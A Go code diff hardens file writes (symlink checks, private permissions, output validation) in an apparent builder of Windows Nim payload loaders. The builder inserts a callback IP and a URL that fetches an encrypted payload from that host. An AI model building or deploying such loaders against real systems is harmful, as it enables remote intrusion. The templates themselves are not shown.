@@ -88,6 +88,8 @@ type BuildOptions struct {
 	KeysDir       string
 	OutputDir     string
 	EnablePatches bool
+	// WriteFile is supplied by the MCP boundary to use its no-follow artifact writer.
+	WriteFile func(path string, data []byte) error
 }
 
 // BuildResult contains paths only after both compiler outputs are nonempty.
@@ -137,6 +139,47 @@ func DefaultPayloadURL(callbackIP string) string {
 	return (&url.URL{Scheme: "https", Host: net.JoinHostPort(callbackIP, "443"), Path: "/payload.enc"}).String()
 }
 
+func writePrivateBuildFile(options BuildOptions, path string, data []byte) error {
+	if options.WriteFile != nil {
+		return options.WriteFile(path, data)
+	}
+	if info, err := os.Lstat(path); err == nil {
+		if !info.Mode().IsRegular() {
+			return fmt.Errorf("output file must be a regular non-symlink file")
+		}
+	} else if !os.IsNotExist(err) {
+		return fmt.Errorf("inspect output file: %w", err)
+	}
+	if err := os.WriteFile(path, data, 0o600); err != nil {
+		return err
+	}
+	return os.Chmod(path, 0o600)
+}
+
+func removePreviousCompilerOutput(path string) error {
+	if _, err := os.Lstat(path); err != nil {
+		if os.IsNotExist(err) {
+			return nil
+		}
+		return fmt.Errorf("inspect previous compiler output: %w", err)
+	}
+	if err := os.Remove(path); err != nil {
+		return fmt.Errorf("remove previous compiler output: %w", err)
+	}
+	return nil
+}
+
+func validateCompilerOutput(path string) error {
+	info, err := os.Lstat(path)
+	if err != nil {
+		return fmt.Errorf("%w: %v", ErrMissingOutput, err)
+	}
+	if !info.Mode().IsRegular() || info.Size() == 0 {
+		return fmt.Errorf("%w: output is not a regular nonempty file", ErrMissingOutput)
+	}
+	return nil
+}
+
 func (c *Compiler) Build(ctx context.Context, options BuildOptions) (BuildResult, error) {
 	if net.ParseIP(options.CallbackIP) == nil {
 		return BuildResult{}, fmt.Errorf("callback_ip must be a valid IPv4 or IPv6 address")
@@ -166,11 +209,18 @@ func (c *Compiler) Build(ctx context.Context, options BuildOptions) (BuildResult
 	if err := os.MkdirAll(options.OutputDir, 0o700); err != nil {
 		return BuildResult{}, fmt.Errorf("create loader output directory: %w", err)
 	}
+	outputInfo, err := os.Lstat(options.OutputDir)
+	if err != nil || !outputInfo.IsDir() || outputInfo.Mode()&os.ModeSymlink != 0 {
+		return BuildResult{}, fmt.Errorf("loader output directory must be a real directory without symlinks")
+	}
+	if err := os.Chmod(options.OutputDir, 0o700); err != nil {
+		return BuildResult{}, fmt.Errorf("secure loader output directory permissions: %w", err)
+	}
 	destinationKeys := filepath.Join(options.OutputDir, "crypto_keys.nim")
-	if filepath.Clean(keysPath) != filepath.Clean(destinationKeys) {
-		if err := os.WriteFile(destinationKeys, keyModule, 0o600); err != nil {
-			return BuildResult{}, fmt.Errorf("copy crypto_keys.nim: %w", err)
-		}
+	// Always rewrite through the private writer, including an in-place key module,
+	// so preexisting 0644 permissions are repaired and final symlinks are rejected.
+	if err := writePrivateBuildFile(options, destinationKeys, keyModule); err != nil {
+		return BuildResult{}, fmt.Errorf("copy crypto_keys.nim: %w", err)
 	}
 
 	remoteSource := filepath.Join(options.OutputDir, "loader_remote.nim")
@@ -182,10 +232,10 @@ func (c *Compiler) Build(ctx context.Context, options BuildOptions) (BuildResult
 	remote = strings.ReplaceAll(remote, "__CALLBACK_IP__", strconv.Quote(options.CallbackIP))
 	remote = strings.ReplaceAll(remote, "__PAYLOAD_URL__", strconv.Quote(options.PayloadURL))
 	local := strings.ReplaceAll(loaderLocalTemplate, "__COMMON__", common)
-	if err := os.WriteFile(remoteSource, []byte(remote), 0o600); err != nil {
+	if err := writePrivateBuildFile(options, remoteSource, []byte(remote)); err != nil {
 		return BuildResult{}, fmt.Errorf("write remote Nim loader: %w", err)
 	}
-	if err := os.WriteFile(localSource, []byte(local), 0o600); err != nil {
+	if err := writePrivateBuildFile(options, localSource, []byte(local)); err != nil {
 		return BuildResult{}, fmt.Errorf("write local Nim loader: %w", err)
 	}
 
@@ -214,12 +264,16 @@ func (c *Compiler) Build(ctx context.Context, options BuildOptions) (BuildResult
 			"c", "-d:release", "-d:mingw", "--cpu:amd64", "--os:windows",
 			"--gcc.exe:x86_64-w64-mingw32-gcc", "--gcc.linkerexe:x86_64-w64-mingw32-gcc",
 			"--nimcache:" + filepath.Join(options.OutputDir, ".nimcache-"+target.name),
-			"-o:" + target.output, target.source,
+			"-o:" + target.output,
 		}
 		environment := []string{}
 		if options.EnablePatches {
 			args = append(args, "-d:enablePatches")
 			environment = append(environment, "ENABLE_PATCHES=1")
+		}
+		args = append(args, target.source)
+		if err := removePreviousCompilerOutput(target.output); err != nil {
+			return BuildResult{}, fmt.Errorf("prepare %s loader output: %w", target.name, err)
 		}
 		commandResult, runErr := runner.Run(ctx, Command{Name: nim, Args: args, Dir: options.OutputDir, Env: environment})
 		if runErr != nil {
@@ -232,12 +286,8 @@ func (c *Compiler) Build(ctx context.Context, options BuildOptions) (BuildResult
 		if commandResult.ExitCode != 0 {
 			return BuildResult{}, fmt.Errorf("Nim compiler failed for %s loader (exit %d):\n%s\n%s", target.name, commandResult.ExitCode, commandResult.Stderr, commandResult.Stdout)
 		}
-		info, statErr := os.Stat(target.output)
-		if statErr != nil || info.Size() == 0 {
-			if statErr != nil {
-				return BuildResult{}, fmt.Errorf("%w: %s loader: %v", ErrMissingOutput, target.name, statErr)
-			}
-			return BuildResult{}, fmt.Errorf("%w: %s loader", ErrMissingOutput, target.name)
+		if err := validateCompilerOutput(target.output); err != nil {
+			return BuildResult{}, fmt.Errorf("%s loader: %w", target.name, err)
 		}
 	}
 	result.Output = strings.Join(outputs, "\n")
